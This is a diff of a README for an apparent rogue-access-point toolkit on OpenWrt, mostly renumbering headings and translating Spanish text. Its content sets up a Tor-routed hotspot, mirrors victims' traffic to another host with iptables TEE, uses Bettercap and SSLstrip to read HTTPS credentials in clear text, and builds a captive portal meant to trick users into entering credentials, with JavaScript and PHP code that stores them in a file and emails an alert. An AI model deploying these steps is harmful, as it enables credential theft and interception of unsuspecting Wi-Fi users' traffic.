@@ -120,10 +120,9 @@ df
 ###  So far, ap with OpenWRT and 4GB of space for tools, captures ... and also add anonymity with tor.
 
 
-# 2 - OpenWrt Tor proxy and anonymizing middlebox setup
+## 2 - Tor proxy and anonymizing setup
 
-## OpenWrt routed AP setup
-### Login to the router via ssh, and take backup of all related configuration files, change the ssh IP according to your setup.
+### A - Login to the router via ssh, and take backup of all related configuration files, change the ssh IP according to your setup.
 ```console
 ssh root@192.168.1.1
 cp /etc/config/network  /etc/config/network.bac
@@ -131,14 +130,14 @@ cp /etc/config/dhcp     /etc/config/dhcp.bac
 cp /etc/config/firewall /etc/config/firewall.bac
 cp /etc/config/wireless /etc/config/wireless.bac
 ```
-### Edit /etc/config/network and add a new network interface wifi
+### B - Edit /etc/config/network and add a new network interface wifi
 ```console
 config interface   'wifi'
     option proto   'static'
     option ipaddr  '192.168.2.1'
     option netmask '255.255.255.0'
 ```
-### Edit /etc/config/dhcp and create new DHCP pool for the wifi interface
+### C - Edit /etc/config/dhcp and create new DHCP pool for the wifi interface
 ```console
 config dhcp 'wifi'
     option interface    'wifi'
@@ -146,7 +145,7 @@ config dhcp 'wifi'
     option limit        '150'    
     option leasetime    '12h' 
 ```
-### Edit /etc/config/firewall and create a new firewall zone wifi and setup forwarding rules
+### D - Edit /etc/config/firewall and create a new firewall zone wifi and setup forwarding rules
 ```console
 config zone
     option name    'wifi'
@@ -163,7 +162,7 @@ config forwarding
     option src     'wan'
     option dest    'wifi'
 ```
-### Edit /etc/config/wireless to modify the existing Wi-Fi hotspot setup, change the option network to wifi from lan in the wifi-iface section.
+### E - Edit /etc/config/wireless to modify the existing Wi-Fi hotspot setup, change the option network to wifi from lan in the wifi-iface section.
 ```console
 config wifi-device    'radio0'
     option type       'mac80211'
@@ -183,33 +182,32 @@ config wifi-iface
     option encryption 'psk2'
     option key        '2GardeniasParaTi'
 ```
-### Bring up the wifi network interface and restart dnsmasq and network service.
+### F - Bring up the wifi network interface and restart dnsmasq and network service.
 ```console
 ifup wifi
 /etc/init.d/dnsmasq  restart
 /etc/init.d/network  restart
 ```
-
 ## OpenWrt tor setup
 
-### Instalar Tor
+### G - Install Tor
 ```console
 opkg update
 opkg install tor
 ```
-### I store the Tor related data in the /etc/tor/data folder instead of /var/lib/tor
+### H - I store the Tor related data in the /etc/tor/data folder instead of /var/lib/tor
 ```console
 mkdir -p /etc/tor/data
 ```
-### Backup 
+### I - Backup 
 ```console
 cp /etc/tor/torrc /etc/tor/torrc.bac
 ```
-### Create a new Tor config file
+### J - Create a new Tor config file
 ```console
 nano /etc/tor/torrc
 ```
-### Configuration:
+### K - Configuration:
 ```console
 DataDirectory /etc/tor/data/
 Log notice file /etc/tor/data/notices.log
@@ -230,21 +228,21 @@ SocksBindAddress 192.168.2.1:9050
 SocksBindAddress 192.168.1.1:9050
 ```
 
-### Tor start:
+### L - Tor start:
 ```console
 /etc/init.d/tor start
 ```
-### Monitor the Tor log data
+### M - Monitor the Tor log data
 ```console
 tail -f /etc/tor/data/notices.log (create first archive if dont exist)
 ```
 edit Tor init script, `/etc/init.d/tor` to successfully start tor at every boot. I've to add some delay before starting the main tor process. Add sleep 30 before the procd_open_instance line close to the end of `/etc/init.d/tor` file.
 
 
-## Firewall rules to forward all internet traffic through Tor network
+## N - Firewall rules to forward all internet traffic through Tor network
 Add iptables rules to forward all traffic from wlan0 interface through Tor network.
 
-### Edit `/etc/firewall.user` file:
+### O - Edit `/etc/firewall.user` file:
 ```console
 tor_rules() {
 iptables -t nat -A PREROUTING -i wlan0 -p tcp --dport 22 -j REDIRECT --to-ports 22
@@ -254,13 +252,13 @@ iptables -t nat -A PREROUTING -i wlan0 -p tcp --syn -j REDIRECT --to-ports 9040
 }
 tor_rules
 ```
-### Restart the firewall service to take the changes effect.
+### P - Restart the firewall service to take the changes effect.
 ```console
 /etc/init.d/firewall restart
 ```
 This rules wouldn't redirect ssh and SOCKS proxy requests from any device connected through WiFi .
 
-### Avoiding  issues due to low RAM
+### Q - Avoiding  issues due to low RAM
 Adding a swap space will improve the scenario to a great extent, 8-16 MB of swap space is fine, it never consumes more than 2-3 MB of swap space.
 To add swap space, it may used a dedicated swap partition or simply create a swap file and use it.
 ```console
@@ -269,13 +267,13 @@ mkswap /swap_file
 echo 95 > /proc/sys/vm/swappiness
 swapon /swap_file
 ```
-### To make it permanent add vm.swappiness=95 to the `/etc/sysctl.conf` file.
+### R - To make it permanent add vm.swappiness=95 to the `/etc/sysctl.conf` file.
 ```console
 echo 'vm.swappiness=95' >>  /etc/sysctl.conf
 ```
 Add swapon /swap_file to `/etc/rc.local` before the `exit 0` line, that's all. Here's how you can check memory usage after activating the swap.
 
-## Test the OpenWrt Tor transparent proxy and auto forwarding
+## S - Test the OpenWrt Tor transparent proxy and auto forwarding
 Connect a device to the new Wi-Fi hotspot, the connected device should receive a IP address in the 192.168.2.0/24 range. Check if Tor working or not, open up https://check.torproject.org/ in a browser to verify.
 
 For check your public IP
@@ -286,61 +284,61 @@ In firefox proxy configuration is pretty simple, open Edit > Preferences > Advan
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/ff_proxy_config.png)
 
 
-# Analyzing with "Remote Wireshark Listener"
+# 3 - Analyzing with "Remote Wireshark Listener"
 
-### SSH on the router with OpenWrt installed (port 22) and install `iptables-mod-tee` with the following command:
+### A - SSH on the router with OpenWrt installed (port 22) and install `iptables-mod-tee` with the following command:
 ```console
 opkg update
 opkg install iptables-mod-tee
 ```
-### Run the following iptables command to "redirect copy of each IP-packet (-s) from the interface (-o) to the ap-IP (-gateway)"
+### B - Run the following iptables command to "redirect copy of each IP-packet (-s) from the interface (-o) to the ap-IP (-gateway)"
 ```console
 iptables -A POSTROUTING -t mangle -o br-lan ! -s 192.168.9.121 -j TEE --gateway 192.168.9.183
 ```
-### Run the following command to "redirect copy of each packet by-IP (-d) from the interface (-o) to ap-IP (-gateway)"
+### C - Run the following command to "redirect copy of each packet by-IP (-d) from the interface (-o) to ap-IP (-gateway)"
 ```console
 iptables -A PREROUTING -t mangle -i br-lan ! -d 192.168.9.121 -j TEE --gateway 192.168.9.183
 ```
-### Capture traffic in Wireshark with the following filter applied:
+### D - Capture traffic in Wireshark with the following filter applied:
 ```console
 (ip.src == 192.168.9.121) || (ip.dst == 192.168.9.121)
 ```
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/wire.png)
 
 ## Capturing communication with tcpdump:
-### SSH on the router and install "tcpdump" with the following command:
+### E - SSH on the router and install "tcpdump" with the following command:
 ```console
 opkg update
 opkg install tcpdump
 ```
-### Execute the following command to listen in the interface (-i) and save the information captured in a file (-w) and with details while doing it (-v).
+### F - Execute the following command to listen in the interface (-i) and save the information captured in a file (-w) and with details while doing it (-v).
 ```console
 tcpdump -i any -v -w pcap.cap
 ```
 Open the pcap.cap file with Wireshark for further analysis.
 
-# Obtain HTTPS credentials with Bettercap and SSLstrip
-### Installation of dependencies
+## Obtain HTTPS credentials with Bettercap and SSLstrip
+### G - Installation of dependencies
 ```console
 apt-get install build-essential ruby-dev libpcap-dev
 ```
-### Clone the repository
+### H - Clone the repository
 ```console
 git clone https://github.com/evilsocket/bettercap
 ```
-### Position ourselves in the project folder
+### I - Position ourselves in the project folder
 ```console
 cd bettercap
 ```
-### Build the gems.
+### J - Build the gems.
 ```console
 gem build bettercap.gemspec
 ```
-### Install the gems
+### K - Install the gems
 ```console
 gem install bettercap*.gem
 ```
-### Open a terminal and write:
+### L - Open a terminal and write:
 ```console
 bettercap
 ```
@@ -364,10 +362,10 @@ We can see the deciphered traffic, and therefore, the credentials in clear text.
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/test1.png)
 
 
-# Capacitive portal for OpenWRT
+# 4 - Capacitive portal for OpenWRT
 Install NoDogSplash through the web interface or from Github
 
-### Install PHP
+### A - Install PHP
 Since the NoDogSplash server is not compatible with PHP, this allows me to use PHP with the default OpenWRT uHTTPd server without installing another independent web server. Installing PHP is easy through SSH with the command
 
 ```console
@@ -377,10 +375,10 @@ If this does not work, make sure you have the line `src/gz barrier_breaker_oldpa
 
 In `/etc/config/uhttpd`, add the interpreter of the line list `.php = /usr/bin/php-cgi` to the 'main' section.
 
-### Set up the welcome page and capture the credentials
+### B - Set up the welcome page and capture the credentials
 We want to create a specific presentation page for our target environment in an attempt to trick users into sending their credentials. We could also try to run malicious JavaScript or serve a malicious file such as an executable file, a browser extension or PDF.
 
-Para capturar las credenciales enviadas, utilizo el siguiente código para el formulario de inicio de sesión (snippet):
+To capture the credentials sent, I use the following code for the login form (snippet):
 ```console
 <script type="text/javascript">
  function submitTextToCapture() {
@@ -397,7 +395,8 @@ Para capturar las credenciales enviadas, utilizo el siguiente código para el fo
 
 ```
 This presentation page is served from the NoDogSplash server (/etc/nodegsplash/htdocs/) using port 2050. After a user enters their credentials and sends them, window.location redirects the user to capture.php that is served from the default value of OpenWRT uHTTPd server (/www/) on port 80. Sending credentials to our capture.php page now gives us the ability to use PHP to perform the actions we want. As an example, I want to store the credentials in the router and send me an email to notify me once the credentials have been captured.
-### To write to a local file I use the PHP fwrite function:
+
+### C - To write to a local file I use the PHP fwrite function:
 ```console
 $username = $_GET["username"];
 $password = $_GET["password"];
@@ -406,14 +405,14 @@ $file = fopen("stored.txt", "a");
 fwrite($file, "Username: " . $username . "\n" . "Password: " . $password . "\n\n");
 fclose($file);
 ```
-### To send an alert by email, install msmtp on the router by executing the command:
+### D - To send an alert by email, install msmtp on the router by executing the command:
 ```console
 opkg install msmtp 
 ```
-### Once installed, edit the configuration file /etc/msmtprc to include mail host information:
+### E - Once installed, edit the configuration file /etc/msmtprc to include mail host information:
 ![](https://github.com/pollonegro/Lan-Dropbox/blob/master/img/mail.png)
 
-El archivo `php.ini` se debe editar para incluir la línea `sendmail_path = "/usr/bin/msmtp -C /etc/msmtprc`. 
+The `php.ini` file must be edited to include the `sendmail_path = "/usr/bin/msmtp -C /etc/msmtprc` line.
 
 The following code in `capture.php` to send an alert by email with certain information about the client and redirect them to a fake error page:
 
